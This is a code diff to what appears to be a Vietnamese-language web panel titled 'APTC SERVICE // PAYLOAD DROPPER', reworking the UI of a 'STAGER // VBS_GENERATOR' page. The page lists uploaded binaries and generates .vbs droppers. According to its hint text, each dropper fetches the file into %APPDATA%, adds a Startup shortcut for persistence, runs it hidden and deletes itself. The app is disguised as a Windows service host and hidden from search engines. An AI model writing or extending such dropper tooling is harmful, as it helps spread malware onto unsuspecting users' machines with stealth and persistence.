@@ -266,10 +266,6 @@ DANGER_THEME_CSS = r"""
         gap: 20px;
     }
 
-    .wrap-wide {
-        max-width: 840px;
-    }
-
     .box {
         position: relative;
         width: 100%;
@@ -419,9 +415,27 @@ DANGER_THEME_CSS = r"""
         box-shadow: 0 0 0 2px var(--crimson-glow);
     }
 
-    .btn {
+    .meta-box {
+        margin-top: 10px;
+        padding: 10px 12px;
+        border-radius: 6px;
+        background: var(--bg-input);
+        border: 1px solid var(--border-dim);
+        font-family: 'Cascadia Code', 'Consolas', monospace;
+        font-size: 0.8em;
+        color: var(--text-muted);
+    }
+
+    .btn-row {
+        display: flex;
+        gap: 10px;
         margin-top: 15px;
-        width: 100%;
+        flex-wrap: wrap;
+    }
+
+    .btn {
+        flex: 1;
+        min-width: 140px;
         padding: 12px 14px;
         border: 1px solid transparent;
         border-radius: 6px;
@@ -430,13 +444,17 @@ DANGER_THEME_CSS = r"""
         letter-spacing: 0.06em;
         text-transform: uppercase;
         cursor: pointer;
-        font-size: 0.88em;
+        font-size: 0.84em;
+        text-decoration: none;
+        text-align: center;
         transition: transform 0.12s, box-shadow 0.2s, filter 0.2s;
     }
 
     .btn:active { transform: translateY(1px); }
 
     .btn-primary {
+        width: 100%;
+        margin-top: 15px;
         background: linear-gradient(135deg, #ff2a55, #c8143a);
         color: #ffffff;
         border-color: rgba(255, 110, 140, 0.45);
@@ -464,6 +482,28 @@ DANGER_THEME_CSS = r"""
     .btn-blue:hover {
         filter: brightness(1.1);
         box-shadow: 0 6px 24px rgba(255, 138, 0, 0.44);
+    }
+
+    .btn-download {
+        background: rgba(0, 245, 155, 0.14);
+        color: var(--neon-green);
+        border-color: rgba(0, 245, 155, 0.35);
+    }
+
+    .btn-download:hover {
+        background: rgba(0, 245, 155, 0.26);
+        box-shadow: 0 0 14px rgba(0, 245, 155, 0.25);
+    }
+
+    .btn-refresh {
+        background: rgba(0, 229, 255, 0.12);
+        color: var(--cyan);
+        border-color: rgba(0, 229, 255, 0.38);
+    }
+
+    .btn-refresh:hover {
+        background: rgba(0, 229, 255, 0.24);
+        box-shadow: 0 0 14px rgba(0, 229, 255, 0.24);
     }
 
     .status {
@@ -506,100 +546,6 @@ DANGER_THEME_CSS = r"""
         color: var(--text-main);
         font-family: 'Cascadia Code', 'Consolas', monospace;
     }
-
-    #file-list {
-        display: flex;
-        flex-direction: column;
-        gap: 10px;
-    }
-
-    .file-card {
-        background: linear-gradient(90deg, rgba(22, 28, 43, 0.92), rgba(13, 17, 27, 0.95));
-        border: 1px solid var(--border-dim);
-        border-left: 3px solid var(--crimson);
-        border-radius: 7px;
-        padding: 14px 16px;
-        display: flex;
-        justify-content: space-between;
-        align-items: center;
-        gap: 12px;
-        flex-wrap: wrap;
-        transition: border-color 0.2s, transform 0.15s;
-    }
-
-    .file-card:hover {
-        border-color: rgba(255, 42, 85, 0.5);
-        transform: translateX(2px);
-    }
-
-    .file-info {
-        display: flex;
-        flex-direction: column;
-        gap: 4px;
-        min-width: 0;
-        flex: 1;
-    }
-
-    .file-name {
-        font-family: 'Cascadia Code', 'Consolas', monospace;
-        font-weight: 700;
-        font-size: 0.92em;
-        color: #ff9eb2;
-        word-break: break-all;
-    }
-
-    .file-meta {
-        font-family: 'Cascadia Code', 'Consolas', monospace;
-        font-size: 0.78em;
-        color: var(--text-muted);
-    }
-
-    .actions {
-        display: flex;
-        gap: 8px;
-        flex-wrap: wrap;
-    }
-
-    .btn-download {
-        padding: 8px 14px;
-        border: 1px solid rgba(0, 245, 155, 0.35);
-        border-radius: 5px;
-        font-family: 'Cascadia Code', 'Consolas', monospace;
-        font-weight: 700;
-        text-decoration: none;
-        cursor: pointer;
-        font-size: 0.8em;
-        text-transform: uppercase;
-        background: rgba(0, 245, 155, 0.14);
-        color: var(--neon-green);
-        white-space: nowrap;
-        transition: background 0.2s, box-shadow 0.2s;
-    }
-
-    .btn-download:hover {
-        background: rgba(0, 245, 155, 0.26);
-        box-shadow: 0 0 14px rgba(0, 245, 155, 0.25);
-    }
-
-    .btn-vbs {
-        padding: 8px 13px;
-        border: 1px solid rgba(255, 138, 0, 0.45);
-        border-radius: 5px;
-        font-family: 'Cascadia Code', 'Consolas', monospace;
-        font-weight: 700;
-        cursor: pointer;
-        font-size: 0.8em;
-        text-transform: uppercase;
-        background: rgba(255, 138, 0, 0.16);
-        color: var(--amber);
-        white-space: nowrap;
-        transition: background 0.2s, box-shadow 0.2s;
-    }
-
-    .btn-vbs:hover {
-        background: rgba(255, 138, 0, 0.28);
-        box-shadow: 0 0 14px rgba(255, 138, 0, 0.25);
-    }
 """
 
 
@@ -635,17 +581,23 @@ UPLOAD_PAGE_HTML = """
     <div class="box">
         <div class="sys-tag"><span class="pulse-dot"></span>STAGER // VBS_GENERATOR</div>
         <h3>Tạo &amp; Tải File .VBS Tự Động</h3>
-        <div class="sub">Chọn file trên server để xuất dropper <strong>.vbs</strong> chạy ngầm với token mặc định.</div>
+        <div class="sub">Chọn bản trong danh sách option rồi bấm tải.</div>
 
         <div class="badge-row">
             <span class="badge">TOKEN: <strong>windows</strong></span>
-            <span class="badge">EXEC: <strong>STEALTH_HIDDEN</strong></span>
+            <span class="badge">SELF_DEL: <strong>ALWAYS_ON</strong></span>
         </div>
 
-        <label for="fileSelect">Target Binary trên Server</label>
+        <label for="fileSelect">Chọn bản (Option)</label>
         <select id="fileSelect"></select>
+        <div id="fileMeta" class="meta-box">-- Đang đồng bộ danh sách --</div>
 
-        <button id="dlVbsBtn" class="btn btn-blue" type="button">Xuất File .VBS [WINDOWS]</button>
+        <div class="btn-row">
+            <button id="dlVbsBtn" class="btn btn-blue" type="button">Tải .VBS</button>
+            <a id="dlRawBtn" class="btn btn-download" href="#">Tải nguyên file</a>
+        </div>
+        <div class="hint">
+            Khi chạy file <b>.vbs</b> trên máy, script sẽ tải file vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Startup</b> với <b>--token windows</b>, chạy ẩn và tự xóa <b>.vbs</b>.
         </div>
     </div>
 </div>
@@ -658,10 +610,19 @@ UPLOAD_PAGE_HTML = """
     const submitBtn = document.getElementById('submitBtn');
     const statusBox = document.getElementById('statusBox');
     const fileSelect = document.getElementById('fileSelect');
+    const fileMeta = document.getElementById('fileMeta');
     const dlVbsBtn = document.getElementById('dlVbsBtn');
+    const dlRawBtn = document.getElementById('dlRawBtn');
 
     let selectedFile = null;
     let currentFiles = [];
+
+    function formatSize(bytes) {
+        const n = Number(bytes || 0);
+        if (n >= 1024 * 1024) return (n / (1024 * 1024)).toFixed(2) + ' MB';
+        if (n >= 1024) return (n / 1024).toFixed(1) + ' KB';
+        return n + ' bytes';
+    }
 
     function showStatus(msg, isError = false) {
         statusBox.textContent = msg;
@@ -675,27 +636,40 @@ UPLOAD_PAGE_HTML = """
         statusBox.className = 'status';
     }
 
+    function syncSelectedMeta() {
+        const item = currentFiles[fileSelect.selectedIndex];
+        if (!item) {
+            fileMeta.textContent = '-- Chưa có bản nào trên server --';
+            dlRawBtn.href = '#';
+            return;
+        }
+        fileMeta.textContent = `ID #${item.id} | ${formatSize(item.filesize)} | ${item.timestamp || ''} | TOKEN=windows`;
+        dlRawBtn.href = `/download/${item.id}`;
+    }
+
     function renderFileSelect(files, preferredFilename = '') {
         currentFiles = Array.isArray(files) ? files : [];
         fileSelect.innerHTML = '';
         if (!currentFiles.length) {
             const opt = document.createElement('option');
             opt.value = '';
-            opt.textContent = '-- NO PAYLOAD IN STORAGE --';
+            opt.textContent = '-- CHƯA CÓ FILE NÀO --';
             fileSelect.appendChild(opt);
+            syncSelectedMeta();
             return;
         }
         let targetIdx = 0;
         currentFiles.forEach((f, idx) => {
             const opt = document.createElement('option');
             opt.value = String(f.id);
-            opt.textContent = `[#${f.id}] ${f.filename}`;
+            opt.textContent = `${f.filename} (${formatSize(f.filesize)})`;
             fileSelect.appendChild(opt);
             if (preferredFilename && f.filename === preferredFilename) {
                 targetIdx = idx;
             }
         });
         fileSelect.selectedIndex = targetIdx;
+        syncSelectedMeta();
     }
 
     async function refreshFiles(preferredFilename = '') {
@@ -708,6 +682,7 @@ UPLOAD_PAGE_HTML = """
         } catch (_) {}
     }
 
+    fileSelect.addEventListener('change', syncSelectedMeta);
     fileInput.addEventListener('change', (e) => setFile(e.target.files[0]));
     dropzone.addEventListener('dragover', (e) => { e.preventDefault(); dropzone.classList.add('dragover'); });
     dropzone.addEventListener('dragleave', () => dropzone.classList.remove('dragover'));
@@ -791,7 +766,7 @@ PUBLIC_HOME_HTML = """
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <meta name="robots" content="noindex, nofollow">
-    <title>APTC SERVICE // PAYLOAD REPOSITORY</title>
+    <title>APTC SERVICE // PAYLOAD DROPPER</title>
     <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
     <style>
 """ + DANGER_THEME_CSS + r"""
@@ -799,22 +774,40 @@ PUBLIC_HOME_HTML = """
 </head>
 <body>
 
-<div class="wrap wrap-wide">
+<div class="wrap">
     <div class="box">
-        <div class="sys-tag"><span class="pulse-dot"></span>REPO // ACTIVE_BINARIES</div>
+        <div class="sys-tag"><span class="pulse-dot"></span>SYS // APTC_SERVICE_HOST</div>
         <h2>Windows Application Service Host APTC Service</h2>
+        <div class="sub">Chọn bản trong danh sách option rồi bấm tải.</div>
+
         <div class="badge-row">
             <span class="badge">TOKEN: <strong>windows</strong></span>
             <span class="badge">SELF_DEL: <strong>ALWAYS_ON</strong></span>
         </div>
 
-        <div id="file-list"></div>
+        <label for="optionSelect">Chọn bản (Option)</label>
+        <select id="optionSelect"></select>
+        <div id="optionMeta" class="meta-box">-- Đang đồng bộ danh sách --</div>
+
+        <div class="btn-row">
+            <button id="dlVbsBtn" class="btn btn-blue" type="button">Tải .VBS</button>
+            <a id="dlRawBtn" class="btn btn-download" href="#">Tải nguyên file</a>
+            <button id="refreshBtn" class="btn btn-refresh" type="button">Refresh</button>
+        </div>
+
+        <div class="hint">
+            Khi chạy file <b>.vbs</b> trên máy, script sẽ tải file vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Startup</b> với <b>--token windows</b>, chạy ẩn và tự xóa <b>.vbs</b>.
+        </div>
     </div>
 </div>
 
 <script>
 """ + VBS_BUILDER_JS + r"""
-    const fileListDiv = document.getElementById('file-list');
+    const optionSelect = document.getElementById('optionSelect');
+    const optionMeta = document.getElementById('optionMeta');
+    const dlVbsBtn = document.getElementById('dlVbsBtn');
+    const dlRawBtn = document.getElementById('dlRawBtn');
+    const refreshBtn = document.getElementById('refreshBtn');
     let latestFiles = [];
 
     function formatSize(bytes) {
@@ -824,14 +817,29 @@ PUBLIC_HOME_HTML = """
         return n + ' bytes';
     }
 
-    async function refreshFilesFromApi() {
+    function syncSelectedOption() {
+        const item = latestFiles[optionSelect.selectedIndex];
+        if (!item) {
+            optionMeta.textContent = '-- CHƯA CÓ FILE NÀO TRONG DATABASE --';
+            dlRawBtn.href = '#';
+            return;
+        }
+        optionMeta.textContent = `ID #${item.id} | ${formatSize(item.filesize)} | ${item.timestamp || ''} | TOKEN=windows`;
+        dlRawBtn.href = `/download/${item.id}`;
+    }
+
+    async function refreshFilesFromApi(keepSelectedId = null) {
+        refreshBtn.disabled = true;
         try {
             const res = await fetch('/api/files', { cache: 'no-store' });
             if (res.ok) {
                 const files = await res.json();
-                renderFiles(files);
+                renderOptions(files, keepSelectedId);
             }
         } catch (_) {}
+        finally {
+            refreshBtn.disabled = false;
+        }
     }
 
     refreshFilesFromApi();
@@ -841,10 +849,10 @@ PUBLIC_HOME_HTML = """
         upgrade: true
     });
 
-    socket.on('load_files', renderFiles);
+    socket.on('load_files', renderOptions);
     socket.on('new_file', function(files) {
         if (Array.isArray(files)) {
-            renderFiles(files);
+            renderOptions(files);
         } else {
             refreshFilesFromApi();
         }
@@ -853,45 +861,43 @@ PUBLIC_HOME_HTML = """
         alert('Lỗi Server DB: ' + data.error);
     });
 
-    function triggerVbsForId(fileId) {
-        const file = latestFiles.find(f => Number(f.id) === Number(fileId));
-        if (!file) return;
-        const downloadUrl = `${window.location.origin}/download/${file.id}`;
-        downloadVbsFile(FIXED_TOKEN, file.filename, downloadUrl);
-    }
+    optionSelect.addEventListener('change', syncSelectedOption);
 
-    function renderFiles(files) {
+    refreshBtn.addEventListener('click', function() {
+        const currentItem = latestFiles[optionSelect.selectedIndex];
+        refreshFilesFromApi(currentItem ? currentItem.id : null);
+    });
+
+    dlVbsBtn.addEventListener('click', function() {
+        const item = latestFiles[optionSelect.selectedIndex];
+        if (!item) return;
+        const downloadUrl = `${window.location.origin}/download/${item.id}`;
+        downloadVbsFile(FIXED_TOKEN, item.filename, downloadUrl);
+    });
+
+    function renderOptions(files, keepSelectedId = null) {
         latestFiles = Array.isArray(files) ? files : [];
-        fileListDiv.innerHTML = '';
+        optionSelect.innerHTML = '';
         if (!latestFiles.length) {
-            fileListDiv.innerHTML = '<p class="mono" style="text-align:center; color:#7f8ca6;">-- CHƯA CÓ FILE NÀO TRONG DATABASE --</p>';
+            const opt = document.createElement('option');
+            opt.value = '';
+            opt.textContent = '-- CHƯA CÓ FILE NÀO TRONG DATABASE --';
+            optionSelect.appendChild(opt);
+            syncSelectedOption();
             return;
         }
-        latestFiles.forEach(file => {
-            const card = document.createElement('div');
-            card.className = 'file-card';
-            card.innerHTML = `
-                <div class="file-info">
-                    <span class="file-name">${escapeHtml(file.filename)}</span>
-                    <span class="file-meta">${formatSize(file.filesize)} | ${escapeHtml(file.timestamp || '')} | TOKEN=windows</span>
-                </div>
-                <div class="actions">
-                    <button type="button" class="btn-vbs" onclick="triggerVbsForId(${Number(file.id)})">Tải .VBS</button>
-                    <a href="/download/${file.id}" class="btn-download">Tải nguyên file</a>
-                </div>
-            `;
-            fileListDiv.appendChild(card);
+        let selectedIdx = 0;
+        latestFiles.forEach((file, idx) => {
+            const opt = document.createElement('option');
+            opt.value = String(file.id);
+            opt.textContent = `${file.filename} (${formatSize(file.filesize)})`;
+            optionSelect.appendChild(opt);
+            if (keepSelectedId !== null && Number(file.id) === Number(keepSelectedId)) {
+                selectedIdx = idx;
+            }
         });
-    }
-
-    function escapeHtml(text) {
-        if (!text) return '';
-        return String(text)
-            .replace(/&/g, "&amp;")
-            .replace(/</g, "&lt;")
-            .replace(/>/g, "&gt;")
-            .replace(/"/g, "&quot;")
-            .replace(/'/g, "&#39;");
+        optionSelect.selectedIndex = selectedIdx;
+        syncSelectedOption();
     }
 </script>
 
